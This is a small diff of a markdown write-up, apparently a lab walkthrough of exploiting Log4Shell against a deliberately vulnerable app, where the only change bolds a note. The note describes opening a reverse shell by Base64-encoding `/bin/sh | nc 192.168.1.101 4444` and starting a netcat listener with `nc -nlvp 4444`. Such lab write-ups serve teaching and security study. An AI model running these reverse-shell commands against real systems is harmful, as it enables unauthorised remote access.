@@ -50,7 +50,7 @@ You can put in any command you want after the "Base64" part of the URL. You just
 
 https://www.base64encode.org/
 
-NOTE: In the example shown above, I opened up a reverse shell by encoding `/bin/sh | nc 192.168.1.101 4444`. I opened up a listener on my Kali machine using `nc -nlvp 4444` before running the exploit so that I would connect to the target machine using netcat. There are many different ways you can gain access to the box as you can send any remote commands over to the target box that you want as long as they are encoded via Base64.
+**NOTE:** In the example shown above, I opened up a reverse shell by encoding `/bin/sh | nc 192.168.1.101 4444`. I opened up a listener on my Kali machine using `nc -nlvp 4444` before running the exploit so that I would connect to the target machine using netcat. There are many different ways you can gain access to the box as you can send any remote commands over to the target box that you want as long as they are encoded via Base64.
 
 ## Worked Cited
 https://github.com/christophetd/log4shell-vulnerable-app
